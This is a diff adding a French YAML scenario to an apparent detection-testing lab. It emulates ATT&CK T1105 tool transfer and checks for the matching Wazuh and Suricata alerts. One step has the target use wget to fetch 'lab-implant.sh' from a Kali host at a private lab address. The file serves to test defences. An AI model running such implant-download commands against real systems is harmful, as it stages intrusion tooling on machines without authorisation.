@@ -1,0 +1,13 @@
+# Transfert d'outil : la cible télécharge lab-implant.sh depuis Kali:8080.
+id: X3
+name: Téléchargement d'un outil (wget)
+techniques: [T1105]
+steps:
+  - { on: kali, run: "sudo systemctl start lab-http.service" }
+  - { on: target, run: "wget -q -O /tmp/lab-implant.sh http://192.168.10.10:8080/lab-implant.sh" }
+expected:
+  - { name: Wazuh 100112 outil téléchargé, source: wazuh, search: "index=hids_wazuh rule_id=100112", min_count: 1 }
+  - { name: Suricata 1000011 téléchargement de script, source: suricata, search: "index=nids_suricata event_type=alert signature_id=1000011", min_count: 1 }
+cleanup:
+  - { on: target, run: "rm -f /tmp/lab-implant.sh" }
+  - { on: kali, run: "sudo systemctl stop lab-http.service" }
